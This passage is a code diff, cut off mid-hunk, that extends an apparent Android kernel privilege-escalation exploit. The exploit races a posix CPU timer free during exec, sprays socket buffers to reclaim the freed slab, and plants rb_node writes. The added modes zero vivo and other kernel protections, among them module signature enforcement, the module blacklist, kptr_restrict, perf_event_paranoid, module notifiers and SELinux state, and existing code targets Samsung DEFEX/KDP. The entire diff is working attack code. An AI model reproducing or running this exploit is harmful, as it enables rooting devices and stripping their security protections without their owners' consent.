@@ -200,6 +200,19 @@ struct target_profile
      * 6.1/6.6/6.12.  `bytes_alloc` is always 8 bytes after `bytes_req`
      * and `ptr` is always 8 bytes after `call_site`. */
     unsigned long long alloc_req_off;
+    /*
+     * Optional vivo vendor guards.  Every field defaults to zero, and a
+     * zero field skips that step, so non-vivo profiles are untouched.
+     */
+    unsigned long long vr_tp_sys_exit_funcs; /* __tracepoint_sys_exit + 0x48 */
+    unsigned long long sig_enforce;          /* bool; write 0 at sym - 7 */
+    unsigned long long module_blacklist;     /* charp array; clear qword */
+    unsigned long long kptr_restrict;        /* int; write 0 */
+    unsigned long long perf_event_paranoid;  /* int; write 0 */
+    unsigned long long module_notify_list;   /* blocking_notifier_head */
+    /* Optional for the tracefs hooks_defend reader (runtime module). */
+    unsigned long long modules_static;       /* struct list_head modules */
+    unsigned long long load_module_static;   /* load_module() text */
 };
 
 static struct target_profile g_cfg;
@@ -236,6 +249,34 @@ static char g_kernel[256] = "unknown";
 #define INIT_USER_NS_STATIC (g_tgt->init_user_ns_static)
 #define INIT_UCOUNTS_STATIC (g_tgt->init_ucounts_static)
 #define INIT_GROUPS_STATIC (g_tgt->init_groups_static)
+
+/* vivo vendor guards (all optional, see target_profile). */
+#define VR_TP_FUNCS_STATIC (g_tgt->vr_tp_sys_exit_funcs)
+#define SIG_ENFORCE_STATIC (g_tgt->sig_enforce)
+#define MODULE_BLACKLIST_STATIC (g_tgt->module_blacklist)
+#define KPTR_RESTRICT_STATIC (g_tgt->kptr_restrict)
+#define PERF_PARANOID_STATIC (g_tgt->perf_event_paranoid)
+#define MODULE_NOTIFY_LIST_STATIC (g_tgt->module_notify_list)
+#define MODULES_STATIC (g_tgt->modules_static)
+#define LOAD_MODULE_STATIC (g_tgt->load_module_static)
+#define MODULE_NOTIFY_HEAD 0x40ULL
+
+/*
+ * Plant kinds beyond the original zero/fake pair.  They let run_plant()
+ * compute a target from the slide it captures itself (the first plant has no
+ * slide yet).  Numbers 0 and 2 keep their old meaning.
+ */
+#define PLANT_ZERO 0
+#define PLANT_PTR 1
+#define PLANT_FAKE 2
+#define PLANT_VRTP 3
+#define PLANT_SIGCHK 4
+#define PLANT_BLACKLIST 5
+#define PLANT_KPTR 6
+#define PLANT_PERF 7
+#define PLANT_NOTIFY 8
+#define PLANT_SELINUX 9
+#define CRED_CAP_EFFECTIVE (FAKE_CAPS_OFF + 0x10)
 
 /* cred_jar: sizeof(struct cred) and kmem_cache size, from BTF. */
 #define TIMER_ALLOC (g_tgt->timer_alloc)
@@ -440,6 +481,18 @@ static void parse_conf_line(char *line)
     else if (!strcmp(key, "defex_creds_hash"))
         g_cfg.defex_creds_hash = num;
     else if (!strcmp(key, "samsung_mode")) g_cfg.samsung_mode = (int)num;
+    else if (!strcmp(key, "vr_tp_sys_exit_funcs"))
+        g_cfg.vr_tp_sys_exit_funcs = num;
+    else if (!strcmp(key, "sig_enforce")) g_cfg.sig_enforce = num;
+    else if (!strcmp(key, "module_blacklist"))
+        g_cfg.module_blacklist = num;
+    else if (!strcmp(key, "kptr_restrict")) g_cfg.kptr_restrict = num;
+    else if (!strcmp(key, "perf_event_paranoid"))
+        g_cfg.perf_event_paranoid = num;
+    else if (!strcmp(key, "module_notify_list"))
+        g_cfg.module_notify_list = num;
+    else if (!strcmp(key, "modules")) g_cfg.modules_static = num;
+    else if (!strcmp(key, "load_module")) g_cfg.load_module_static = num;
 }
 
 /* A kernel release may or may not carry the "-4k" userspace suffix. */
@@ -737,6 +790,39 @@ static int selfcheck_profile(void)
              " (%s)\n", maxoff + TIMER_NODE_OFF, end, ss,
              end <= ss ? "fits" : "spills -> run_plant retries");
     }
+    if (VR_TP_FUNCS_STATIC)
+        CHECK((VR_TP_FUNCS_STATIC & 7) == 0 &&
+              VR_TP_FUNCS_STATIC >= LINEAR_MAX,
+              "vr_tp_sys_exit_funcs %#llx is an aligned image address",
+              (unsigned long long)VR_TP_FUNCS_STATIC);
+    if (SIG_ENFORCE_STATIC)
+        CHECK(SIG_ENFORCE_STATIC >= LINEAR_MAX,
+              "sig_enforce %#llx is above the direct map",
+              (unsigned long long)SIG_ENFORCE_STATIC);
+    if (MODULE_BLACKLIST_STATIC)
+        CHECK(MODULE_BLACKLIST_STATIC >= LINEAR_MAX,
+              "module_blacklist %#llx is above the direct map",
+              (unsigned long long)MODULE_BLACKLIST_STATIC);
+    if (KPTR_RESTRICT_STATIC)
+        CHECK(KPTR_RESTRICT_STATIC >= LINEAR_MAX,
+              "kptr_restrict %#llx is above the direct map",
+              (unsigned long long)KPTR_RESTRICT_STATIC);
+    if (PERF_PARANOID_STATIC)
+        CHECK(PERF_PARANOID_STATIC >= LINEAR_MAX,
+              "perf_event_paranoid %#llx is above the direct map",
+              (unsigned long long)PERF_PARANOID_STATIC);
+    if (MODULE_NOTIFY_LIST_STATIC)
+        CHECK(MODULE_NOTIFY_LIST_STATIC >= LINEAR_MAX,
+              "module_notify_list %#llx is above the direct map",
+              (unsigned long long)MODULE_NOTIFY_LIST_STATIC);
+    if (MODULES_STATIC)
+        CHECK(MODULES_STATIC >= LINEAR_MAX,
+              "modules %#llx is above the direct map",
+              (unsigned long long)MODULES_STATIC);
+    if (LOAD_MODULE_STATIC)
+        CHECK(LOAD_MODULE_STATIC >= LINEAR_MAX,
+              "load_module %#llx is above the direct map",
+              (unsigned long long)LOAD_MODULE_STATIC);
 #undef CHECK
 
     logf("[selfcheck] %s (%d failure%s)\n", bad ? "FAILED" : "ok", bad,
@@ -755,17 +841,46 @@ struct child_report
     int ruid, reuid, rsuid;
     /* 1 when the plant already set euid, so no setuid(0) was issued. */
     int skipped;
+    int ksu_ret, ksu_errno;
 };
 
-static _Atomic int g_go, g_stop, g_locker_started, g_locker_cpu;static _Atomic int g_exec_tid, g_target_tgid;
+struct cve_go_msg
+{
+    unsigned long long slide;
+    unsigned long long notify_list;
+    unsigned long long modules;
+    unsigned long long load_module;
+    char cmd;
+};
+
+struct bsp_msg
+{
+    unsigned int magic;
+    unsigned int pad;
+    unsigned long long arg;
+};
+
+#define BSP_MSG_MAGIC  0x42535031u
+#define BSP_MSG_MAGIC2 0x42535032u
+#define BSP_MSG_MAGIC3 0x42535033u
+#define BSP_ATTR_INSKO_ONESHOT 0x558ULL
+#define BSP_STATE_SLOTS 0x140ULL
+#define BSP_STATE_MAP 0x148ULL
+
+static _Atomic int g_go, g_stop, g_locker_started, g_locker_cpu;
+static _Atomic int g_exec_tid, g_target_tgid, g_abort;
 static void *g_frag_base;
 static size_t g_frag_len;
-static int g_ready_w = -1, g_ack_r = -1, g_tid_w = -1;
+static int g_ready_w = -1, g_ack_r = -1, g_tid_w = -1, g_pick_r = -1;
+static int g_defer_arm, g_strict_plant;
+static timer_t g_timers[NTIMERS];
+static size_t g_spray_len;
 static int g_timer_go_r = -1, g_timer_go_w = -1;
 static int g_cpu = CPU_TRIG;
 static unsigned long long g_base;
 static unsigned long long g_slide;
 static int g_held;
+static pid_t g_last_victim;
 static int g_fake_stage;
 /* Samsung endgame: DEFEX creds_hash clear + KDP-safe ksud exec. */
 static int g_samsung_stage;
@@ -775,6 +890,18 @@ static int g_probe;
 static int g_selinux_target; /* single write goes to selinux_state */
 static unsigned long long g_child_task;
 static unsigned g_t_page_alloc, g_t_page_free;
+
+struct page_alloc_ev
+{
+    unsigned long long pfn;
+    unsigned long long ts;
+    unsigned order;
+    int pid;
+};
+
+static struct page_alloc_ev g_palloc[65536];
+static int g_palloc_n;
+static unsigned long long g_palloc_seq;
 
 static void logf(const char *fmt, ...);
 
@@ -1479,6 +1606,81 @@ static int scan_timer_allocs(const unsigned char *b, size_t n, int pid,
             out[cnt++] = ptr;
     }
     return cnt;
+}
+
+/*
+ * Capture mm_page_alloc records with a stream-order stamp.  The raw trace
+ * layout is [i-8] type, [i-4] pid, [i] pfn, [i+8] order.
+ */
+static void scan_page_allocs(const unsigned char *b, size_t n)
+{
+    for (size_t i = 16; i + 12 <= n; i += 4)
+    {
+        unsigned type = u32(b, i - 8) & 0xffff;
+        unsigned long long pfn;
+        unsigned order;
+
+        if (type != g_t_page_alloc)
+            continue;
+        pfn = u64(b, i);
+        order = u32(b, i + 8);
+        if (pfn >= (1ULL << 26) || order > 10)
+            continue;
+        if (g_palloc_n >= (int)(sizeof(g_palloc) / sizeof(g_palloc[0])))
+            continue;
+        g_palloc[g_palloc_n].pfn = pfn;
+        g_palloc[g_palloc_n].ts = ++g_palloc_seq;
+        g_palloc[g_palloc_n].order = order;
+        g_palloc[g_palloc_n].pid = (int)u32(b, i - 4);
+        g_palloc_n++;
+    }
+}
+
+static int slab_alloc_seen(unsigned long long slab_pfn)
+{
+    for (int i = 0; i < g_palloc_n; i++)
+        if (g_palloc[i].pfn == slab_pfn)
+            return 1;
+    return 0;
+}
+
+static int alloc_covers_pfn(unsigned long long pfn, unsigned order,
+                            unsigned long long target)
+{
+    return order <= 3 && target >= pfn &&
+           target < pfn + (1ULL << order);
+}
+
+static int pre_alloc_covered(unsigned long long target_pfn,
+                             unsigned long long slab_pfn, int etid)
+{
+    unsigned long long last_ts = 0;
+    int slab_own_seen = 0;
+    int covered = 0;
+
+    for (int i = 0; i < g_palloc_n; i++)
+    {
+        struct page_alloc_ev *pe = &g_palloc[i];
+
+        if (pe->pfn == slab_pfn && pe->order == (unsigned)SLAB_ORDER &&
+            pe->pid == etid)
+            slab_own_seen = 1;
+    }
+    if (!slab_own_seen)
+        return 0;
+    for (int i = 0; i < g_palloc_n; i++)
+    {
+        struct page_alloc_ev *pe = &g_palloc[i];
+
+        if (pe->ts < last_ts ||
+            !alloc_covers_pfn(pe->pfn, pe->order, target_pfn))
+            continue;
+        last_ts = pe->ts;
+        covered = !(pe->pfn == slab_pfn &&
+                    pe->order == (unsigned)SLAB_ORDER &&
+                    pe->pid == etid);
+    }
+    return covered;
 }
 
 /*
@@ -2297,10 +2499,12 @@ static int locker_fn(void *x)
     unsigned slot = (unsigned)atomic_fetch_add(&g_locker_cpu, 1);
     (void)x;
     pin(slot ? 3 : 1);
-    while (!atomic_load(&g_go))
+    while (!atomic_load(&g_go) && !atomic_load(&g_abort))
         sched_yield();
+    if (atomic_load(&g_abort))
+        _exit(0);
     atomic_fetch_add(&g_locker_started, 1);
-    while (!atomic_load(&g_stop))
+    while (!atomic_load(&g_stop) && !atomic_load(&g_abort))
     {
         syscall(SYS_mprotect, g_frag_base, g_frag_len, prot);
         prot = prot == PROT_NONE ? PROT_READ : PROT_NONE;
@@ -2312,8 +2516,10 @@ static int killer_fn(void *x)
     int tid, tgid;
     (void)x;
     pin(2);
-    while (!(tid = atomic_load(&g_exec_tid)))
+    while (!(tid = atomic_load(&g_exec_tid)) && !atomic_load(&g_abort))
         sched_yield();
+    if (atomic_load(&g_abort))
+        _exit(0);
     tgid = atomic_load(&g_target_tgid);
     for (;;)
     {
@@ -2323,6 +2529,41 @@ static int killer_fn(void *x)
         sched_yield();
     }
     syscall(SYS_tgkill, tgid, tgid, SIGKILL);
+    /*
+     * Strict (vivo) plants need the lockers to stay contending until the
+     * dying task is actually gone: if they stop right after the SIGKILL,
+     * the exec can race through exec_mmap and posix_cpu_timers_exit before
+     * the slab is reclaimed, leaving no stale node to reap.
+     */
+    if (g_strict_plant)
+    {
+        for (int i = 0; i < 2000; i++)
+        {
+            char path[48], buf[256];
+            int fd;
+
+            snprintf(path, sizeof(path), "/proc/%d/stat", tgid);
+            fd = open(path, O_RDONLY);
+            if (fd >= 0)
+            {
+                ssize_t n = read(fd, buf, sizeof(buf) - 1);
+
+                close(fd);
+                if (n > 0)
+                {
+                    char *p;
+
+                    buf[n] = 0;
+                    p = strrchr(buf, ')');
+                    if (p && p[1] == ' ' && p[2] == 'Z')
+                        break;
+                }
+            }
+            if (syscall(SYS_tgkill, tgid, tgid, 0) < 0 && errno == ESRCH)
+                break;
+            usleep(200);
+        }
+    }
     atomic_store(&g_stop, 1);
     _exit(0);
 }
@@ -2357,25 +2598,86 @@ static void *exec_thread(void *x)
     dormant.it_value.tv_sec = 3600;
 
     if (write(g_ready_w, &b, 1) != 1)
-        _exit(117);
-    if (read(g_ack_r, &ack, 1) != 1)
-        _exit(118);
-
-    for (int i = 0; i < NTIMERS; i++)
     {
-        timer_t t;
-        struct sigevent *e = (i == VICTIM_IDX) ? &ev_victim : &ev_none;
-        if (timer_create(CLOCK_THREAD_CPUTIME_ID, e, &t))
-            _exit(120);
-        if (i == VICTIM_IDX && !g_probe &&
-            timer_settime(t, 0, &dormant, NULL))
-            _exit(121);
+        atomic_store(&g_abort, 1);
+        _exit(117);
+    }
+    if (read(g_ack_r, &ack, 1) != 1)
+    {
+        atomic_store(&g_abort, 1);
+        _exit(118);
+    }
+
+    if (g_defer_arm)
+    {
+        /* PLANT_PTR: sigevent is fixed at timer_create(); create every
+         * timer victim-shaped and arm only the one the parent selects. */
+        for (int i = 0; i < NTIMERS; i++)
+            if (timer_create(CLOCK_THREAD_CPUTIME_ID, &ev_victim,
+                             &g_timers[i]))
+            {
+                atomic_store(&g_abort, 1);
+                _exit(120);
+            }
+    }
+    else
+    {
+        for (int i = 0; i < NTIMERS; i++)
+        {
+            struct sigevent *e = (i == VICTIM_IDX) ? &ev_victim : &ev_none;
+            if (timer_create(CLOCK_THREAD_CPUTIME_ID, e, &g_timers[i]))
+            {
+                atomic_store(&g_abort, 1);
+                _exit(120);
+            }
+            if (i == VICTIM_IDX && !g_probe && !g_defer_arm &&
+                timer_settime(g_timers[i], 0, &dormant, NULL))
+            {
+                atomic_store(&g_abort, 1);
+                _exit(121);
+            }
+        }
     }
     {
         int tid = (int)syscall(SYS_gettid);
-        atomic_store(&g_exec_tid, tid);
         if (write(g_tid_w, &tid, sizeof(tid)) != sizeof(tid))
+        {
+            atomic_store(&g_abort, 1);
             _exit(122);
+        }
+    }
+    {
+        int pick = 0;
+
+        /* The parent validates every timer allocation and selects the
+         * victim index (fixed VICTIM_IDX, or any full slab for PLANT_PTR).
+         * A bad or missing selection exits here, before exec, so no stale
+         * timer or zombie is created. */
+        alarm(30);
+        if (g_pick_r >= 0)
+        {
+            if (read(g_pick_r, &pick, sizeof(pick)) != sizeof(pick))
+            {
+                alarm(0);
+                atomic_store(&g_abort, 1);
+                _exit(124);
+            }
+        }
+        else
+            pick = VICTIM_IDX + 1;
+        alarm(0);
+        if (pick <= 0 || pick > NTIMERS)
+        {
+            atomic_store(&g_abort, 1);
+            _exit(125);
+        }
+        if (g_defer_arm &&
+            timer_settime(g_timers[pick - 1], 0, &dormant, NULL))
+        {
+            atomic_store(&g_abort, 1);
+            _exit(121);
+        }
+        atomic_store(&g_exec_tid, (int)syscall(SYS_gettid));
     }
     /* Keep the target paused until the parent has captured V and armed the
      * spray; the free still has not happened at this point. */
@@ -2384,7 +2686,10 @@ static void *exec_thread(void *x)
         char tgo;
 
         if (read(g_timer_go_r, &tgo, 1) != 1)
+        {
+            atomic_store(&g_abort, 1);
             _exit(124);
+        }
     }
     atomic_store(&g_go, 1);
     while (atomic_load(&g_locker_started) < LOCKERS)
@@ -2402,17 +2707,29 @@ static void run_target(void)
     atomic_store(&g_target_tgid, (int)getpid());
     pin(2);
     if (prepare_fragmented_range())
+    {
+        atomic_store(&g_abort, 1);
         _exit(110);
+    }
     for (int i = 0; i < LOCKERS; i++)
         if (spawn_vm_helper(locker_fn) < 0)
+        {
+            atomic_store(&g_abort, 1);
             _exit(111);
+        }
     if (spawn_vm_helper(killer_fn) < 0)
+    {
+        atomic_store(&g_abort, 1);
         _exit(112);
+    }
     sigemptyset(&set);
     sigaddset(&set, SIGRTMIN);
     pthread_sigmask(SIG_BLOCK, &set, NULL);
     if (pthread_create(&th, NULL, exec_thread, NULL))
+    {
+        atomic_store(&g_abort, 1);
         _exit(114);
+    }
     for (;;)
         sched_yield();
 }
@@ -2465,6 +2782,33 @@ static void build_payload(unsigned char *buf, size_t off,
     memset(buf, 0, SOCKBUF);
     *(unsigned long long *)(buf + off + 0x00) = parent;
     *(unsigned long long *)(buf + off + 0x10) = target;
+}
+
+/*
+ * Multi-page rb_node payload.  A send of up to 8 pages is copied into page
+ * fragments starting at offset 0 of each page, so a node at V+0x78 can land
+ * at page q of the send for q=0..7.  Cover every q; the copy is identical
+ * for order-0/1/2/3 allocations and fallback fragments.
+ */
+static void build_nodes(unsigned char *buf, size_t len, unsigned long long V,
+                        unsigned long long A, unsigned long long target,
+                        int kind)
+{
+    size_t base = (size_t)(V & (PAGE - 1));
+    size_t node = (size_t)TIMER_NODE_OFF;
+
+    memset(buf, 0, len);
+    for (int q = 0; q < 8; q++)
+    {
+        size_t off = (size_t)q * (size_t)PAGE + base + node;
+
+        if (off + 0x18 > len)
+            break;
+        *(unsigned long long *)(buf + off + 0x00) =
+            (kind == PLANT_PTR) ? A : 0;
+        *(unsigned long long *)(buf + off + 0x08) = 0;
+        *(unsigned long long *)(buf + off + 0x10) = target;
+    }
 }
 
 /*
@@ -2882,10 +3226,28 @@ static int read_panic_on_warn(void)
 
 struct plant_res
 {
-    unsigned long long A;
+    unsigned long long V, A, slab_pfn;
     int ok;
     int retry;
 };
+
+static const char *plant_mode_name(int mode)
+{
+    switch (mode)
+    {
+    case PLANT_ZERO: return "zero";
+    case PLANT_PTR: return "ptr";
+    case PLANT_FAKE: return "fake";
+    case PLANT_SELINUX: return "selinux";
+    case PLANT_VRTP: return "vrtp";
+    case PLANT_SIGCHK: return "sigchk";
+    case PLANT_BLACKLIST: return "blacklist";
+    case PLANT_KPTR: return "kptr";
+    case PLANT_PERF: return "perf";
+    case PLANT_NOTIFY: return "notify";
+    default: return "zero";
+    }
+}
 
 static void run_plant(unsigned long long target, int tag, int mode,
                       struct plant_res *res, unsigned char *raw);
@@ -2905,7 +3267,7 @@ static int stage_write(unsigned long long target, int mode,
         pool_reset();
         memset(&r, 0, sizeof(r));
         logf("[+] stage %s target=%#llx mode=%s attempt=%d\n", what, target,
-             mode == 2 ? "fake" : "zero", attempt);
+             plant_mode_name(mode), attempt);
         run_plant(target, 1, mode, &r, raw);
         if (r.ok)
         {
@@ -3063,34 +3425,61 @@ static long read_fd(int fd, unsigned char *buf, size_t cap)
  * rb_erase on kernel data and panic.  Ordering the two events inside one
  * scan makes "reclaimed" mean what run_plant needs it to mean.
  */
-static void scan_reclaim(const unsigned char *b, size_t n,
-                         unsigned long long pfn, int *free_seen, int *hit)
+static int spray_pid_match(int pid)
+{
+    for (int j = 0; j < SPRAY_THREADS; j++)
+        if (pid == atomic_load(&g_spray_tids[j]))
+            return 1;
+    return 0;
+}
+
+/*
+ * cover=1 accepts any order 0..3 spray allocation whose order-range covers
+ * the victim page v_pfn (multi-page rb_node payload); cover=0 keeps the
+ * original exact order/pfn match for the legacy single-page paths.
+ */
+static void scan_reclaim_cover(const unsigned char *b, size_t n,
+                               unsigned long long slab_pfn,
+                               unsigned long long v_pfn, int cover,
+                               int *free_seen, int *hit)
 {
     for (size_t i = 16; i + 12 <= n; i += 4)
     {
-        unsigned type;
+        unsigned type = u32(b, i - 8) & 0xffff;
+        unsigned long long pfn = u64(b, i);
+        unsigned order = u32(b, i + 8);
+        int pid = (int)u32(b, i - 4);
 
-        if (u64(b, i) != pfn || (int)u32(b, i + 8) != (int)SLAB_ORDER)
-            continue;
-        type = u32(b, i - 8) & 0xffff;
         if (type == g_t_page_free)
         {
-            *free_seen = 1;
+            if (pfn == slab_pfn && order == (unsigned)SLAB_ORDER)
+                *free_seen = 1;
             continue;
         }
-        if (type != g_t_page_alloc || !*free_seen)
+        if (type != g_t_page_alloc || !*free_seen ||
+            !spray_pid_match(pid))
             continue;
+        if (cover)
         {
-            int pid = (int)u32(b, i - 4);
-
-            for (int j = 0; j < SPRAY_THREADS; j++)
-                if (pid == atomic_load(&g_spray_tids[j]))
-                {
-                    *hit = 1;
-                    return;
-                }
+            if (order <= 3 && v_pfn >= pfn &&
+                v_pfn < pfn + (1ULL << order))
+            {
+                *hit = 1;
+                return;
+            }
+        }
+        else if (pfn == slab_pfn && order == (unsigned)SLAB_ORDER)
+        {
+            *hit = 1;
+            return;
         }
     }
+}
+
+static void scan_reclaim(const unsigned char *b, size_t n,
+                         unsigned long long pfn, int *free_seen, int *hit)
+{
+    scan_reclaim_cover(b, n, pfn, pfn, 0, free_seen, hit);
 }
 
 /*
@@ -3116,6 +3505,8 @@ struct reclaim_watch
 {
     unsigned char *raw;
     unsigned long long pfn;
+    unsigned long long v_pfn;
+    int cover;
     _Atomic int stop;
     /*
      * Set by the parent when the PCP slabinfo gate confirms the victim's
@@ -3150,7 +3541,8 @@ static void *reclaim_watcher(void *x)
 
             if (m <= 0)
                 continue;
-            scan_reclaim(w->raw, (size_t)m, w->pfn, &free, &hit);
+            scan_reclaim_cover(w->raw, (size_t)m, w->pfn, w->v_pfn,
+                               w->cover, &free, &hit);
             if (free && !atomic_load(&w->free_seen))
             {
                 w->free_ms = now_ms() - w->start_ms;
@@ -3199,7 +3591,7 @@ static void *spray_thread(void *x)
     {
         int k = a->sock_first + (w % a->sock_count);
 
-        if (send(g_pool[k][0], a->payload, SOCKBUF, MSG_DONTWAIT) > 0)
+        if (send(g_pool[k][0], a->payload, g_spray_len ? g_spray_len : SOCKBUF, MSG_DONTWAIT) > 0)
             atomic_fetch_add(&g_send_ok, 1);
         else
             atomic_fetch_add(&g_send_err, 1);
@@ -3236,7 +3628,7 @@ static void *spray_thread(void *x)
         {
             int k = a->sock_first + (w % a->sock_count);
 
-            if (send(g_pool[k][0], a->payload, SOCKBUF, MSG_DONTWAIT) > 0)
+            if (send(g_pool[k][0], a->payload, g_spray_len ? g_spray_len : SOCKBUF, MSG_DONTWAIT) > 0)
                 atomic_fetch_add(&g_send_ok, 1);
             else
                 atomic_fetch_add(&g_send_err, 1);
@@ -3246,44 +3638,101 @@ static void *spray_thread(void *x)
     return NULL;
 }
 
+static int vendor_conf_enabled(void)
+{
+    return VR_TP_FUNCS_STATIC || SIG_ENFORCE_STATIC ||
+           MODULE_BLACKLIST_STATIC || KPTR_RESTRICT_STATIC ||
+           PERF_PARANOID_STATIC || MODULE_NOTIFY_LIST_STATIC;
+}
+
+static int strict_plant_mode(int mode)
+{
+    if (mode == PLANT_PTR || mode == PLANT_SELINUX || mode == PLANT_VRTP ||
+        mode == PLANT_SIGCHK || mode == PLANT_BLACKLIST ||
+        mode == PLANT_KPTR || mode == PLANT_PERF || mode == PLANT_NOTIFY)
+        return 1;
+    if (mode == PLANT_ZERO)
+        return vendor_conf_enabled();
+    return 0;
+}
+
+static void plant_reject(pid_t T, int pick_fd, const char *fmt, ...)
+{
+    int go = -1;
+    int st = 0;
+    char msg[1024];
+    va_list ap;
+
+    if (pick_fd >= 0)
+    {
+        (void)!write(pick_fd, &go, sizeof(go));
+        close(pick_fd);
+    }
+    if (g_timer_go_w >= 0)
+    {
+        close(g_timer_go_w);
+        g_timer_go_w = -1;
+    }
+    trace_stop();
+    waitpid(T, &st, 0);
+    va_start(ap, fmt);
+    vsnprintf(msg, sizeof(msg), fmt, ap);
+    va_end(ap);
+    logf("%s", msg);
+}
+
 static void run_plant(unsigned long long target, int tag, int mode,
                       struct plant_res *res, unsigned char *raw)
 {
-    unsigned long long ptrs[NTIMERS];
-    unsigned long long pfn = 0, slab_pfn = 0;
+    unsigned long long ptrs[NTIMERS], timers[NTIMERS], kept[NTIMERS];
+    unsigned long long slab_base_arr[NTIMERS];
+    int slab_cnt[NTIMERS], own[NTIMERS];
+    unsigned long long pfn = 0, slab_pfn = 0, v_pfn = 0;
+    unsigned long long V = 0, A = 0, site0 = 0;
+    const unsigned long long node_off = TIMER_NODE_OFF;
     long slab_base = -1;
     unsigned char *payload = NULL;
     pthread_t th[SPRAY_THREADS];
     pthread_t watch_th;
     struct spray_arg args[SPRAY_THREADS];
     struct reclaim_watch watch;
-    int ready_p[2], ack_p[2], tid_p[2], timer_go[2];
+    int ready_p[2], ack_p[2], tid_p[2], timer_go[2], pick_p[2];
+    int strict = strict_plant_mode(mode);
+    int use_nodes = strict;
+    int pick = -1, slab_own = 0, nrec = 0, nkeep = 0, free_seen = 0;
+    long n = 0;
+
     memset(res, 0, sizeof(*res));
     memset(&watch, 0, sizeof(watch));
-    /* stage_write resets the pool per attempt; direct callers arrive with
-     * the run-long pool already filled, so this is a no-op there. */
     pool_fill();
-    if (pipe(ready_p) || pipe(ack_p) || pipe(tid_p) || pipe(timer_go))
+    if (pipe(ready_p) || pipe(ack_p) || pipe(tid_p) || pipe(timer_go) ||
+        pipe(pick_p))
     {
         logf("[-] plant%d pipe failed\n", tag);
         return;
     }
+    g_defer_arm = (mode == PLANT_PTR);
     pid_t T = fork();
     if (T < 0)
     {
         logf("[-] plant%d fork failed\n", tag);
         return;
     }
+    if (T > 0)
+        g_last_victim = T;
     if (T == 0)
     {
         close(ready_p[0]);
         close(ack_p[1]);
         close(tid_p[0]);
         close(timer_go[1]);
+        close(pick_p[1]);
         g_ready_w = ready_p[1];
         g_ack_r = ack_p[0];
         g_tid_w = tid_p[1];
         g_timer_go_r = timer_go[0];
+        g_pick_r = pick_p[0];
+        g_strict_plant = strict;
         run_target();
         _exit(115);
     }
@@ -3291,11 +3740,21 @@ static void run_plant(unsigned long long target, int tag, int mode,
     close(ack_p[0]);
     close(tid_p[1]);
     close(timer_go[0]);
+    close(pick_p[0]);
     g_timer_go_w = timer_go[1];
+    int pick_w = pick_p[1];
     char ch;
+
     if (read(ready_p[0], &ch, 1) != 1)
     {
         logf("[-] plant%d trigger never ready\n", tag);
+        if (pick_w >= 0)
+            close(pick_w);
+        if (g_timer_go_w >= 0)
+        {
+            close(g_timer_go_w);
+            g_timer_go_w = -1;
+        }
         kill(T, SIGKILL);
         waitpid(T, NULL, 0);
         return;
@@ -3308,133 +3767,365 @@ static void run_plant(unsigned long long target, int tag, int mode,
         logf("[-] exec tid not received\n");
 
     /*
-     * The exec thread is paused after creating its 4096 timers.  Capture V,
-     * the slab pfn and the linear-map base now, before the exec/free, so the
-     * spray is already running when the victim slab returns to the buddy.
+     * Capture the timer allocations while the exec thread waits at the
+     * pick gate.  Strict (vivo) plants require every timer allocation: the
+     * parent's index is the child's g_timers[] index.  Legacy paths keep the
+     * original single capture.
      */
-    long n = read_cpu(g_cpu, raw, 48u << 20);
-    unsigned long long kept[NTIMERS];
-    unsigned long long V = 0, site0 = 0;
-    unsigned long long vslab;
-    int nrec, nkeep = 0, slab_own = 0, free_seen = 0;
-
-    nrec = n > 0 ? scan_timer_allocs(raw, (size_t)n, etid, ptrs, NTIMERS,
-                                     &site0)
-                 : 0;
-    if (!nrec || !site0)
+    g_palloc_n = 0;
+    g_palloc_seq = 0;
+    if (strict)
     {
-        trace_stop();
-        kill(T, SIGKILL);
-        waitpid(T, NULL, 0);
-        logf("[-] plant%d victim not captured (recs=%d)\n", tag, nrec);
-        return;
-    }
-    {
-        int ns = 0, np = 0;
-        unsigned long long base;
-
-        base = plant_base(raw, (size_t)n, etid, ptrs, nrec, &ns, &np);
-        if (!base)
-            base = g_base;
-        if (!base || base < LINEAR_MIN || base > LINEAR_MAX)
+        for (int attempt = 0; attempt < 8 && nrec < NTIMERS; attempt++)
         {
-            trace_stop();
-            kill(T, SIGKILL);
-            waitpid(T, NULL, 0);
-            logf("[-] plant%d bad base=%#llx ns=%d np=%d recs=%d\n",
-                 tag, base, ns, np, nrec);
+            int got;
+
+            usleep(20000);
+            n = read_cpu(g_cpu, raw, 48u << 20);
+            if (n <= 0)
+                continue;
+            {
+                int before = nrec;
+
+                scan_page_allocs(raw, (size_t)n);
+                got = scan_timer_allocs(raw, (size_t)n, etid,
+                                        timers + nrec, NTIMERS - nrec,
+                                        &site0);
+                nrec += got;
+                (void)before;
+            }
+        }
+    }
+    else
+    {
+        n = read_cpu(g_cpu, raw, 48u << 20);
+        if (n > 0)
+        {
+            scan_page_allocs(raw, (size_t)n);
+            nrec = scan_timer_allocs(raw, (size_t)n, etid, timers, NTIMERS,
+                                     &site0);
+        }
+    }
+
+    if (strict)
+    {
+        int max_own = TIMER_ALLOC ? (int)(SLAB_SIZE / TIMER_ALLOC) : 0;
+        int nslab = 0;
+
+        if ((mode == PLANT_VRTP && !VR_TP_FUNCS_STATIC) ||
+            (mode == PLANT_SIGCHK && !SIG_ENFORCE_STATIC) ||
+            (mode == PLANT_BLACKLIST && !MODULE_BLACKLIST_STATIC) ||
+            (mode == PLANT_KPTR && !KPTR_RESTRICT_STATIC) ||
+            (mode == PLANT_PERF && !PERF_PARANOID_STATIC) ||
+            (mode == PLANT_NOTIFY && !MODULE_NOTIFY_LIST_STATIC) ||
+            (mode == PLANT_SELINUX && !SELINUX_STATE_STATIC) ||
+            (mode == PLANT_PTR && !target))
+        {
+            plant_reject(T, pick_w,
+                         "[-] plant%d mode=%s missing conf symbol\n",
+                         tag, plant_mode_name(mode));
             return;
         }
-        g_base = base;
-        /*
-         * The linear map is [base, LINEAR_MAX) on this VA layout;
-         * physical RAM is sparse and extends well past 16 GiB, so do not
-         * bound by RAM size.  A pointer outside this window is a stale
-         * kmem record or a mis-scanned site collision and must not shift
-         * the victim index.
-         */
-        for (int i = 0; i < nrec; i++)
-            if (ptrs[i] >= base && ptrs[i] < LINEAR_MAX)
-                kept[nkeep++] = ptrs[i];
-        logf("[+] plant%d base=%#llx slabs=%d pfns=%d recs=%d kept=%d\n",
-             tag, base, ns, np, nrec, nkeep);
-    }
-    if (nkeep <= VICTIM_IDX)
-    {
-        trace_stop();
-        kill(T, SIGKILL);
-        waitpid(T, NULL, 0);
-        logf("[-] plant%d victim index missing (kept=%d)\n", tag, nkeep);
-        return;
-    }
-    V = kept[VICTIM_IDX];
-    vslab = V & SLAB_MASK;
-    /*
